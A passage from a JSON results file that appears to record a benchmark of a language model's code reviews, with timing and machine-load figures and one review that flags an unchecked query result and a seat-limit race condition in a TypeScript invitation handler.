server.\n```",
+   "reasoning_chars": 15252
+  },
+  "toctou-seat-limit": {
+   "seconds": 244.33,
+   "first_token_seconds": 4.78,
+   "prompt_tokens": 4760,
+   "completion_tokens": 3590,
+   "prefill_tok_s": 995.1,
+   "decode_tok_s": 15.0,
+   "finish": "stop",
+   "content": "```yaml\nreview:\n  estimated_effort_to_review_[1-5]: 3\n  relevant_tests: |\n    Yes\n  key_issues_to_review:\n    - relevant_file: |\n        src/invitations/accept.ts\n      issue_header: |\n        Possible Bug\n      issue_content: |\n        If the organization no longer exists (e.g., it was deleted after the invitation was created), the query returns an empty array and `orgs[0]` is `undefined`. Accessing `.plan` on it throws a `TypeError` instead of a meaningful domain error. This will surface as a 500 to the caller.\n      start_line: 28\n      end_line: 29\n      existing_code: |\n    const { rows: orgs } = await db.query('SELECT plan FROM organizations WHERE id = $1', [invite.orgId])\n    const seatLimit = seatLimitFor(orgs[0].plan)\n      improved_code: |\n    const { rows: orgs } = await db.query('SELECT plan FROM organizations WHERE id = $1', [invite.orgId])\n    if (!orgs[0]) {\n      throw new InvitationError('invalid')\n    }\n    const seatLimit = seatLimitFor(orgs[0].plan)\n    - relevant_file: |\n        src/invitations/accept.ts\n      issue_header: |\n        Race Condition\n      issue_content: |\n        The seat-limit check (`countMembers` + comparison) and the `INSERT INTO memberships` are separate, non-atomic operations. Two concurrent accepts for the same org can both read the same seat count, both pass the `seatsUsed >= seatLimit` guard, and both insert—causing the org to exceed its plan's seat limit. This is especially likely when an admin sends multiple invitations at once and recipients click simultaneously. The check-and-insert should be wrapped in a transaction (e.g., `BEGIN` … `COMMIT` on a dedicated client, with a row-level lock on the org or an advisory lock) so the count and insert are atomic.\n      start_line: 28\n      end_line: 40\n  security_concerns: |\n    No\n```",
+   "reasoning_chars": 12566
+  }
+ },
+ "machine_before": {
+  "loadavg": [
+   "20.46",
+   "24.59",
+   "35.84"
+  ],
+  "mem_available_gb": 39.2,
+  "swap_used_gb": 13.8
+ },
+ "first_request_seconds": 2.14,
+ "speed": {
+  "seconds": 71.09,
+  "first_token_seconds": 29.07,
+  "prompt_tokens": 21076,
+  "completion_tokens": 512,
+  "prefill_tok_s": 725.0,
+  "decode_tok_s": 12.2,
+  "finish": "length",
+  "reasoning_chars": 2319
+ },
+ "gpu_reviews": {
+  "error": "HTTPError: HTTP Error 400: Bad Request"
+ },
+ "two_parallel": {
+  "wall_seconds": 682.4,
+  "tok_s_total": 9.2
+ },
+ "gpu_run": {
+  "error": "HTTPError: HTTP Error 400: Bad Request"
+ },
+ "machine_after": {
+  "loadavg": [
+   "44.06",
+   "39.03",
+   "38.61"
+  ],
+  "mem_available_gb": 32.9,
+  "swap_used_gb": 24.9
+ },
+ "median_review_seconds": 431.48
+}
